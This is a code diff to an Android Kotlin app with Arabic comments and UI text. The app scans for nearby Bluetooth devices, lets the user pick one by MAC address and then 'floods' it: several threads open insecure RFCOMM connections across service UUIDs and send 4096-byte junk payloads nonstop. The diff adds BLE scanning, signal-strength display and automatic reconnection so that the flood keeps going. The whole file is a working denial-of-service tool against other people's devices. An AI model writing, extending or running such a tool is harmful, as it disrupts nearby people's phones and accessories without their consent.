@@ -4,6 +4,9 @@ import android.Manifest
 import android.bluetooth.BluetoothAdapter
 import android.bluetooth.BluetoothDevice
 import android.bluetooth.BluetoothSocket
+import android.bluetooth.le.ScanCallback
+import android.bluetooth.le.ScanResult
+import android.bluetooth.le.ScanSettings
 import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
@@ -11,12 +14,15 @@ import android.content.IntentFilter
 import android.content.SharedPreferences
 import android.os.Build
 import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
 import android.widget.*
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import java.io.OutputStream
 import java.text.SimpleDateFormat
 import java.util.*
+import java.util.concurrent.atomic.AtomicInteger
 import kotlin.concurrent.thread
 
 class MainActivity : AppCompatActivity() {
@@ -36,7 +42,10 @@ class MainActivity : AppCompatActivity() {
     private val adapter: BluetoothAdapter? = BluetoothAdapter.getDefaultAdapter()
     private var isFlooding = false
     private var isScanning = false
-    private val foundDevices = mutableMapOf<String, String>() // MAC -> Name
+    private val packetsSent = AtomicInteger(0)
+
+    // MAC -> (TextView, name, mac, rssi)
+    private val deviceViews = mutableMapOf<String, Pair<TextView, String>>()
     private lateinit var prefs: SharedPreferences
 
     private val UUIDs = listOf(
@@ -47,19 +56,36 @@ class MainActivity : AppCompatActivity() {
         UUID.fromString("0000112F-0000-1000-8000-00805F9B34FB")  // PBAP
     )
 
-    private val receiver = object : BroadcastReceiver() {
+    // حلقة تحديث الشرطات اللحظية
+    private val uiHandler = Handler(Looper.getMainLooper())
+    private val refreshRunnable = object : Runnable {
+        override fun run() {
+            if (isScanning) {
+                refreshDeviceBars()
+                uiHandler.postDelayed(this, 1000)
+            }
+        }
+    }
+
+    private val classicReceiver = object : BroadcastReceiver() {
         override fun onReceive(context: Context, intent: Intent) {
             if (BluetoothDevice.ACTION_FOUND == intent.action) {
                 val device: BluetoothDevice? =
                     intent.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE)
+                val rssi = intent.getShortExtra(BluetoothDevice.EXTRA_RSSI, Short.MIN_VALUE).toInt()
                 device?.let {
-                    val mac = it.address
                     val name = try { it.name ?: "بدون اسم" } catch (e: SecurityException) { "بدون اسم" }
-                    if (!foundDevices.containsKey(mac)) {
-                        foundDevices[mac] = name
-                        addDeviceButton(name, mac)
-                    }
+                    addOrUpdateDevice(it.address, name, rssi)
                 }
+            }
+        }
+    }
+
+    private val bleCallback = object : ScanCallback() {
+        override fun onScanResult(callbackType: Int, result: ScanResult?) {
+            result?.device?.let {
+                val name = try { it.name ?: result.scanRecord?.deviceName ?: "بدون اسم" } catch (e: SecurityException) { "بدون اسم" }
+                addOrUpdateDevice(it.address, name, result.rssi)
             }
         }
     }
@@ -85,12 +111,10 @@ class MainActivity : AppCompatActivity() {
 
         requestPermissions()
 
-        // حفظ الـ MAC تلقائياً عند التغيير
         macInput.setOnFocusChangeListener { _, _ ->
             prefs.edit().putString("last_mac", macInput.text.toString()).apply()
         }
 
-        // شريط التمرير (1 إلى 10)
         threadSeekBar.setOnSeekBarChangeListener(object : SeekBar.OnSeekBarChangeListener {
             override fun onProgressChanged(seekBar: SeekBar?, progress: Int, fromUser: Boolean) {
                 val count = progress + 1
@@ -125,21 +149,93 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun requestPermissions() {
+        val perms = mutableListOf<String>()
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
-            ActivityCompat.requestPermissions(this, arrayOf(
-                Manifest.permission.BLUETOOTH_SCAN,
-                Manifest.permission.BLUETOOTH_CONNECT
-            ), 1)
+            perms.add(Manifest.permission.BLUETOOTH_SCAN)
+            perms.add(Manifest.permission.BLUETOOTH_CONNECT)
         } else {
-            ActivityCompat.requestPermissions(this,
-                arrayOf(Manifest.permission.ACCESS_FINE_LOCATION), 1)
+            perms.add(Manifest.permission.ACCESS_FINE_LOCATION)
         }
+        ActivityCompat.requestPermissions(this, perms.toTypedArray(), 1)
     }
 
     private fun appendLog(msg: String) {
         val time = SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(Date())
         runOnUiThread {
             logText.append("\n[$time] $msg")
+            // Keep log short
+            val text = logText.text.toString()
+            if (text.length > 4000) {
+                logText.text = text.substring(text.length - 3000)
+            }
+        }
+    }
+
+    // استخراج شدة الإشارة من الاسم أو تحديثها
+    private fun rssiBars(rssi: Int): String {
+        return when {
+            rssi >= -50 -> "📶▂▄▆█"
+            rssi >= -65 -> "📶▂▄▆░"
+            rssi >= -80 -> "📶▂▄░░"
+            rssi >= -90 -> "📶▂░░░"
+            else -> "📶░░░░"
+        }
+    }
+
+    private fun rssiColor(rssi: Int): Int {
+        return when {
+            rssi >= -50 -> 0xFF2E7D32.toInt() // أخضر
+            rssi >= -65 -> 0xFF1565C0.toInt() // أزرق
+            rssi >= -80 -> 0xFFF9A825.toInt() // أصفر
+            else -> 0xFFC62828.toInt()          // أحمر
+        }
+    }
+
+    private fun addOrUpdateDevice(mac: String, name: String, rssi: Int) {
+        val bars = rssiBars(rssi)
+        val displayText = "$bars  $name\n        $mac  ($rssi dBm)"
+
+        runOnUiThread {
+            if (deviceViews.containsKey(mac)) {
+                val tv = deviceViews[mac]!!.first
+                tv.text = displayText
+                tv.setTextColor(rssiColor(rssi))
+                // Store latest rssi in tag
+                tv.tag = rssi
+            } else {
+                val tv = TextView(this)
+                tv.text = displayText
+                tv.textSize = 14f
+                tv.setTextColor(rssiColor(rssi))
+                tv.setPadding(16, 16, 16, 16)
+                tv.setBackgroundColor(0xFFE3F2FD.toInt())
+                tv.tag = rssi
+                val params = LinearLayout.LayoutParams(
+                    LinearLayout.LayoutParams.MATCH_PARENT,
+                    LinearLayout.LayoutParams.WRAP_CONTENT
+                )
+                params.setMargins(0, 4, 0, 4)
+                tv.layoutParams = params
+                tv.setOnClickListener {
+                    macInput.setText(mac)
+                    prefs.edit().putString("last_mac", mac).apply()
+                    statusText.text = "الحالة: تم اختيار $name"
+                    if (isScanning) stopScan()
+                }
+                devicesList.addView(tv)
+                deviceViews[mac] = Pair(tv, name)
+            }
+        }
+    }
+
+    private fun refreshDeviceBars() {
+        // نعيد ترتيب/تلوين حسب tag المحدث
+        runOnUiThread {
+            for ((_, pair) in deviceViews) {
+                val tv = pair.first
+                val rssi = tv.tag as? Int ?: continue
+                tv.setTextColor(rssiColor(rssi))
+            }
         }
     }
 
@@ -150,28 +246,50 @@ class MainActivity : AppCompatActivity() {
         }
         if (isScanning) return
         if (adapter.isDiscovering) adapter.cancelDiscovery()
-        foundDevices.clear()
+
+        deviceViews.clear()
         devicesList.removeAllViews()
         isScanning = true
         scanProgress.visibility = android.view.View.VISIBLE
         scanProgress.progress = 0
         stopScanBtn.isEnabled = true
         statusText.text = "الحالة: جاري البحث..."
+        appendLog("بدء البحث (Classic + BLE + المقترنة)")
 
-        registerReceiver(receiver, IntentFilter(BluetoothDevice.ACTION_FOUND))
+        // 1) إظهار الأجهزة المقترنة فوراً
+        try {
+            adapter.bondedDevices?.forEach { d ->
+                val name = try { d.name ?: "بدون اسم" } catch (e: SecurityException) { "بدون اسم" }
+                addOrUpdateDevice(d.address, "$name (مقترن)", -70)
+            }
+        } catch (e: SecurityException) {}
+
+        // 2) Classic Discovery
+        registerReceiver(classicReceiver, IntentFilter(BluetoothDevice.ACTION_FOUND))
         adapter.startDiscovery()
 
-        // محاكاة شريط التقدم والانتهاء بعد 12 ثانية
+        // 3) BLE Scan
+        try {
+            val scanner = adapter.bluetoothLeScanner
+            val settings = ScanSettings.Builder()
+                .setScanMode(ScanSettings.SCAN_MODE_LOW_LATENCY)
+                .build()
+            scanner?.startScan(null, settings, bleCallback)
+        } catch (e: Exception) {
+            appendLog("BLE scan غير متاح: ${e.message}")
+        }
+
+        // 4) شريط تقدم وهمي + تحديث لحظي للشرطات
+        uiHandler.post(refreshRunnable)
+
         thread {
             for (i in 1..100) {
                 if (!isScanning) break
-                Thread.sleep(120)
+                Thread.sleep(150)
                 runOnUiThread { scanProgress.progress = i }
             }
             runOnUiThread {
-                if (isScanning) {
-                    stopScan()
-                }
+                if (isScanning) stopScan()
             }
         }
     }
@@ -179,28 +297,13 @@ class MainActivity : AppCompatActivity() {
     private fun stopScan() {
         if (!isScanning) return
         isScanning = false
-        try { unregisterReceiver(receiver) } catch (e: Exception) {}
+        try { unregisterReceiver(classicReceiver) } catch (e: Exception) {}
+        try { adapter?.bluetoothLeScanner?.stopScan(bleCallback) } catch (e: Exception) {}
         adapter?.cancelDiscovery()
         scanProgress.visibility = android.view.View.GONE
         stopScanBtn.isEnabled = false
-        statusText.text = "الحالة: تم إيقاف البحث (${foundDevices.size} جهاز)"
-        appendLog("انتهى البحث، عدد الأجهزة: ${foundDevices.size}")
-    }
-
-    private fun addDeviceButton(name: String, mac: String) {
-        runOnUiThread {
-            val btn = Button(this)
-            btn.text = "$name\n$mac"
-            btn.setBackgroundColor(0xFFE3F2FD.toInt())
-            btn.setTextColor(0xFF0D47A1.toInt())
-            btn.setOnClickListener {
-                macInput.setText(mac)
-                prefs.edit().putString("last_mac", mac).apply()
-                statusText.text = "الحالة: تم اختيار $name"
-                if (isScanning) stopScan()
-            }
-            devicesList.addView(btn)
-        }
+        statusText.text = "الحالة: تم إيقاف البحث (${deviceViews.size} جهاز)"
+        appendLog("انتهى البحث، عدد الأجهزة: ${deviceViews.size}")
     }
 
     private fun startFlood(mac: String) {
@@ -217,47 +320,48 @@ class MainActivity : AppCompatActivity() {
         }
 
         isFlooding = true
+        packetsSent.set(0)
         startBtn.isEnabled = false
         stopBtn.isEnabled = true
         statusText.text = "الحالة: جاري الإغراق..."
-        appendLog("بدء الإغراق على $mac")
-
+        appendLog("بدء الإغراق المستمر على $mac")
         adapter?.cancelDiscovery()
+
         val threadCount = threadSeekBar.progress + 1
 
         for (i in 0 until threadCount) {
             val uuid = UUIDs[i % UUIDs.size]
             thread {
-                try {
-                    val socket: BluetoothSocket =
-                        device.createInsecureRfcommSocketToServiceRecord(uuid)
-                    socket.connect()
+                var socket: BluetoothSocket? = null
+                while (isFlooding) {
+                    try {
+                        socket = device.createInsecureRfcommSocketToServiceRecord(uuid)
+                        socket.connect()
+                        val output: OutputStream = socket.outputStream
+                        val payload = ByteArray(4096) { 0x41 }
 
-                    val output: OutputStream = socket.outputStream
-                    var count = 0
-
-                    while (isFlooding) {
-                        val size = when (count % 4) {
-                            0 -> 512
-                            1 -> 1024
-                            2 -> 2048
-                            else -> 4096
-                        }
-                        val payload = ByteArray(size) { 0x41 }
-                        try {
+                        var localCount = 0
+                        while (isFlooding) {
                             output.write(payload)
                             output.flush()
-                            count++
-                            if (count % 50 == 0) {
-                                appendLog("Thread $i (UUID:${uuid.toString().take(8)}) أرسل $count دفعة")
+                            localCount++
+                            packetsSent.incrementAndGet()
+
+                            if (localCount % 50 == 0) {
+                                val total = packetsSent.get()
+                                runOnUiThread {
+                                    statusText.text = "الحالة: جاري الإغراق... (${total} حزمة)"
+                                }
+                                appendLog("Thread $i أرسل $localCount حزمة")
                             }
-                        } catch (e: Exception) {
-                            break
                         }
+                    } catch (e: Exception) {
+                        // Auto-Reconnect: نقفل ونحاول تاني فوراً
+                    } finally {
+                        try { socket?.close() } catch (e: Exception) {}
                     }
-                    socket.close()
-                } catch (e: Exception) {
-                    appendLog("Thread $i فشل: ${e.message}")
+                    // تأخير بسيط جداً قبل إعادة المحاولة عشان منستهلكش معالج الموبايل
+                    try { Thread.sleep(100) } catch (e: Exception) {}
                 }
             }
         }
@@ -267,7 +371,9 @@ class MainActivity : AppCompatActivity() {
         super.onDestroy()
         isFlooding = false
         isScanning = false
-        try { unregisterReceiver(receiver) } catch (e: Exception) {}
+        uiHandler.removeCallbacks(refreshRunnable)
+        try { unregisterReceiver(classicReceiver) } catch (e: Exception) {}
+        try { adapter?.bluetoothLeScanner?.stopScan(bleCallback) } catch (e: Exception) {}
         adapter?.cancelDiscovery()
     }
 }
